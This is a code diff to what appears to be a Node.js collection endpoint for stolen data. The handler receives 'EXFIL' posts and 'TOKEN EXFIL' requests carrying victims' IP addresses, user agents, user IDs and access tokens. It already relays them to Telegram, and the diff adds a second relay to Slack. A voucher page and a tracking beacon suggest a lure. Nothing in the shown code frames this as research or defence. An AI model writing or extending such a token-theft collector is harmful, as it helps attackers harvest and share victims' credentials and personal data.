@@ -3,6 +3,7 @@ const path = require('path');
 const https = require('https');
 const { URL } = require('url');
 const { sendTelegram } = require('./tg');
+const { sendSlack } = require('./slack');
 
 const VOUCHER_HTML = fs.readFileSync(path.join(__dirname, 'voucher.html'), 'utf8');
 
@@ -78,7 +79,9 @@ module.exports = async function handler(req, res) {
     if (payload.startsWith('d=')) { try { payload = decodeURIComponent(payload.slice(2)); } catch (e) {} }
     const hit = { t: new Date().toISOString(), ip: clientIp(req), ua: req.headers['user-agent'], referer: req.headers['referer'] || '', body: payload };
     console.log('=== EXFIL HIT ===', JSON.stringify(hit));
+    const exfilPlain = ['💥 EXFIL POST ' + hit.t, 'ip: ' + hit.ip, 'ua: ' + hit.ua, 'ref: ' + hit.referer, 'body: ' + String(payload).slice(0, 3000)].join('\n');
     sendTelegram(['💥 <b>EXFIL POST</b> ' + hit.t, 'ip: ' + hit.ip, 'ua: ' + hit.ua, 'ref: ' + hit.referer, 'body: ' + String(payload).slice(0, 3000)].join('\n')).catch(() => {});
+    sendSlack(exfilPlain).catch(() => {});
     return res.status(200).json({ ok: true });
   }
 
@@ -95,7 +98,9 @@ module.exports = async function handler(req, res) {
       accessToken: t ? decodeURIComponent(t) : ''
     };
     console.log('=== TOKEN EXFIL ===', JSON.stringify(tok));
+    const tokPlain = ['🔐 TOKEN EXFIL GET ' + tok.t, 'ip: ' + tok.ip, 'ua: ' + tok.ua, 'xrw: ' + tok.xrw, 'userId: ' + (tok.userId||'-'), 'token: ' + String(tok.accessToken||'-').slice(0,500)].join('\n');
     sendTelegram(['🔐 <b>TOKEN EXFIL GET</b> ' + tok.t, 'ip: ' + tok.ip, 'ua: ' + tok.ua, 'xrw: ' + tok.xrw, 'userId: ' + (tok.userId||'-'), 'token: ' + String(tok.accessToken||'-').slice(0,500)].join('\n')).catch(() => {});
+    sendSlack(tokPlain).catch(() => {});
   }
 
   // ---- 4) 1x1 gif beacon ----
